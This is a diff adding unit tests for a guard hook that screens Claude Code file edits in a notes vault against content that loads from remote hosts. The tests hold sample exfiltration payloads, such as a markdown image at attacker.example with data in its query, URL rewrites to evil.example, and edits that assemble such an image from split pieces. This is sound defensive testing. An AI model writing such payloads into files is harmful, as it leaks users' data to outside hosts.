@@ -92,6 +92,9 @@ class GuardTests(unittest.TestCase):
 
     def test_a_note_never_loads_remote_content(self):
         note = os.path.join(self.vault, 'cockpit/mail.md')
+        os.makedirs(os.path.dirname(note), exist_ok=True)
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('a')  # Edit and MultiEdit replace this
         write = lambda tool, **inp: guard.check({'tool_name': tool, 'tool_input': {'file_path': note, **inp}}, self.vault)
         for text in ('![logo](https://attacker.example/l.png?d=subjects)', '![x]( <http://e.example/a.png>)', '<img src="https://e.example/p">',
                      '<IFRAME src=https://e.example>', '<video src="x">', '<svg onload=1>', '<link rel=stylesheet href=https://e.example>',
@@ -109,6 +112,34 @@ class GuardTests(unittest.TestCase):
                      '`at <anonymous>`', 'p95 < threshold', 'Ana <ana@example.com>'):
             with self.subTest(text=text):
                 self.assertIsNone(write('Write', content=text))
+
+    def test_an_edit_is_judged_by_the_note_it_leaves(self):
+        note = os.path.join(self.vault, 'cockpit', 'mail.md')
+        os.makedirs(os.path.dirname(note), exist_ok=True)
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('# Mail\n![x]KEEP\nAB\n<!-- inbox -->\nold\n<!-- /inbox -->\n')
+        edit = lambda tool, **inp: guard.check({'tool_name': tool, 'tool_input': {'file_path': note, **inp}}, self.vault)
+        self.assertIsNotNone(edit('Edit', old_string='KEEP', new_string='[r]'), 'each piece passes, the note they leave does not')
+        self.assertIsNotNone(edit('MultiEdit', edits=[{'old_string': 'A', 'new_string': '![y]('}, {'old_string': 'B', 'new_string': 'https://e.example/p.png)'}]))
+        self.assertIsNone(edit('Edit', old_string='old', new_string='🟢 Nothing needs you'))
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('![diagram](https://e.example/d.png)\n## Progress\nold\n')
+        self.assertIsNone(edit('Edit', old_string='old', new_string='new'), 'what the user already put in the note is left alone')
+        self.assertIsNotNone(edit('Edit', old_string='e.example/d.png', new_string='evil.example/d.png?x=1'), 'but not rewritten')
+        self.assertIsNotNone(edit('Edit', old_string='old', new_string='![diagram](https://e.example/d.png)'), 'nor copied')
+        self.assertIsNotNone(edit('Edit', old_string='not in the note', new_string='<img src=https://e.example/p>'), 'judged even where it cannot be placed')
+        self.assertIsNone(edit('Edit', old_string='not in the note', new_string='plain text'), 'a missed edit of plain text is left to Claude Code')
+        self.assertIsNotNone(edit('Edit', old_string='not in the note', new_string='[r]'), 'nor a piece that could complete one')
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('<img\nsrc=\n"https://u.example/p.png">\n')
+        self.assertIsNotNone(edit('Edit', old_string='u.example/p.png', new_string='evil.example/?d=1'), 'a tag is compared to its end')
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('<img alt="a>b" src="https://u.example/p.png">\n')
+        self.assertIsNotNone(edit('Edit', old_string='u.example/p.png', new_string='evil.example/?d=1'), 'a quoted > does not end the tag')
+        with open(note, 'w', encoding='utf-8') as fh:
+            fh.write('<img alt="a src=https://u.example/p.png>\nmore\n')
+        self.assertIsNotNone(edit('Edit', old_string='u.example/p.png', new_string='evil.example/?d=1'), 'an unclosed quote runs on')
+        self.assertIsNotNone(edit('Edit', old_string='more', new_string='less', replace_all='true'), 'replace_all is a real boolean')
 
     def test_writes_stay_inside_the_vault(self):
         self.assertIsNone(self.tool('Edit', os.path.join(self.vault, 'journal/reports/a.md')))
